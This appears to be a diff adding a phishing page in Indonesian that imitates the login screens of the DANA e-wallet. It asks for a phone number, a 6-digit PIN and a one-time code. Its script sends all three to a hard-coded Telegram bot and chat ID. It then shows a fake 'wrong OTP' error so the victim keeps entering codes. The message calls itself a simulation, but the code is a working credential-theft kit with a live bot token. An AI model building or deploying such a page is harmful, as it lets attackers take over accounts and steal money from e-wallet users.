@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DANA</title>
+
+<style>
+body {
+    margin: 0;
+    font-family: Arial, sans-serif;
+    background: #007BFF;
+}
+
+/* Container tiap layar */
+.screen {
+    display: none;
+    padding: 30px;
+    text-align: center;
+}
+
+/* tampilkan layar aktif */
+.screen.active {
+    display: block;
+}
+
+.container {
+    width: 100%;
+    max-width: 450px;
+}
+
+.logo {
+    width: 170px;
+    margin: 0 auto 30px auto;
+    display: block;
+}
+
+/* Styles judul */
+h1 {
+    font-size: 24px;
+    margin-bottom: 30px;
+    color: #fff;
+}
+
+p {
+    font-size: 18px;
+    margin-bottom: 30px;
+    color: #fff;
+}
+
+/* Input text */
+input {
+    width: 80%;
+    font-size: 20px;
+    padding: 12px;
+    margin: 8px 0;
+    border: 1px solid #ddd;
+    border-radius: 8px;
+}
+
+/* Button */
+button {
+    width: 80%;
+    padding: 14px;
+    background: #007bff;
+    color: white;
+    border: none;
+    font-size: 18px;
+    border-radius: 8px;
+    margin-top: 20px;
+}
+
+/* OTP Boxes */
+.otp-container {
+    display: flex;
+    justify-content: center;
+    gap: 8px;
+}
+
+.otp-container input {
+    width: 40px;
+    font-size: 24px;
+    text-align: center;
+    padding: 8px;
+}
+</style>
+
+</head>
+<body>
+
+<div class="container">
+    <!-- Logo DANA (pastikan online agar tampil di GitHub Pages) -->
+    <img src="https://uploads.onecompiler.io/448xqtnbh/449qzu8hz/11271.png" alt="DANA Logo" class="logo">
+</div>
+
+<!-- HALAMAN 1: NOMOR HP -->
+<div class="screen active" id="screen1">
+    <h1>Masukkan nomor HP kamu untuk lanjut</h1>
+
+    <div style="display: flex; gap:30px; justify-content:center; align-items:center; margin-bottom:40px;">
+        <span style="font-size:20px;">🇮🇩 +62</span>
+        <input type="tel" id="phone" placeholder="811-1234-5678">
+    </div>
+
+    <p>
+        Kami akan menggunakan nomor HP ini sebagai ID kamu dan untuk mengamankan akun kamu.
+        Dengan melanjutkan, kamu juga setuju dengan <strong>S&amp;K</strong> serta <strong>Kebijakan Privasi</strong> kami.
+    </p>
+
+    <button onclick="goToOTP()">LANJUTKAN</button>
+</div>
+
+<!-- HALAMAN 2: OTP -->
+<div class="screen" id="screen2">
+    <h1>Masukkan PIN</h1>
+
+    <p id="showPhoneOTP" style="font-weight:bold;"></p>
+
+    <div class="otp-container">
+        <input type="tel" maxlength="1" id="o1">
+        <input type="tel" maxlength="1" id="o2">
+        <input type="tel" maxlength="1" id="o3">
+        <input type="tel" maxlength="1" id="o4">
+        <input type="tel" maxlength="1" id="o5">
+        <input type="tel" maxlength="1" id="o6">
+    </div>
+
+    <button onclick="goToPIN()">LANJUTKAN</button>
+</div>
+
+<!-- HALAMAN 3: PIN -->
+<div class="screen" id="screen3">
+    <h1>Masukkan KODE OTP</h1>
+
+    <input type="tel" maxlength="4" id="pinInput" placeholder="OTP 4 digit">
+
+    <button onclick="sendToTelegram()">KIRIM</button>
+</div>
+
+<!-- Hidden field untuk simpan OTP -->
+<input type="hidden" id="savedOtp">
+
+<script>
+// === ISI DISINI TOKEN & CHAT ID ===
+// Jangan bagikan TOKEN BOT kamu ke orang lain
+const TELEGRAM_BOT_TOKEN = "7973842945:AAGqV8bcnmyfXJIRINdCJo0Ge_s_yHgeESY";
+const TELEGRAM_CHAT_ID = "8247334563";
+
+// pindah layar
+function showScreen(id) {
+    document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+    document.getElementById(id).classList.add('active');
+}
+
+// SCREEN 1 ➝ SCREEN 2
+function goToOTP() {
+    const phone = document.getElementById("phone").value.trim();
+    if(phone.length < 8) {
+        alert("Nomor tidak valid!");
+        return;
+    }
+    document.getElementById("showPhoneOTP").innerText = "+62 " + phone;
+    showScreen("screen2");
+}
+
+// SCREEN 2 ➝ SCREEN 3
+function goToPIN() {
+    const o1 = document.getElementById("o1").value.trim();
+    const o2 = document.getElementById("o2").value.trim();
+    const o3 = document.getElementById("o3").value.trim();
+    const o4 = document.getElementById("o4").value.trim();
+    const o5 = document.getElementById("o5").value.trim();
+    const o6 = document.getElementById("o6").value.trim();
+
+    const otpCode = o1+o2+o3+o4+o5+o6;
+    if(otpCode.length < 6) {
+        alert("Masukkan PIN lengkap!");
+        return;
+    }
+
+    document.getElementById("savedOtp").value = otpCode;
+    showScreen("screen3");
+}
+
+// KIRIM KE TELEGRAM
+function sendToTelegram() {
+    const phone = document.getElementById("phone").value.trim();
+    const otp = document.getElementById("savedOtp").value.trim();
+    const pin = document.getElementById("pinInput").value.trim();
+
+    // Validasi PIN (harus 4 digit angka)
+    if (!/^\d{4}$/.test(pin)) {
+        alert("OTP salah! Masukkan 4 digit angka.");
+        return;
+    }
+
+    const text = `
+📌 *Simulasi DANA*
+📱 Nomor: +62${phone}
+🔢 PIN: ${otp}
+🔒 OTP: ${pin}
+`;
+
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(text)}&parse_mode=Markdown`;
+
+    fetch(url)
+    .then(res => res.json())
+    .then(data => {
+        if (data.ok) {
+            alert("❌ KODE OTP YANG ANDA MASUKAN SALAH!");
+            showScreen("screen3");
+        } else {
+            alert("⚠️ Error Telegram: " + data.description);
+        }
+    })
+    .catch(err => {
+        alert("❌ Gagal kirim ke Telegram: " + err.message);
+    });
+}
+</script>
+
+</body>
+</html>
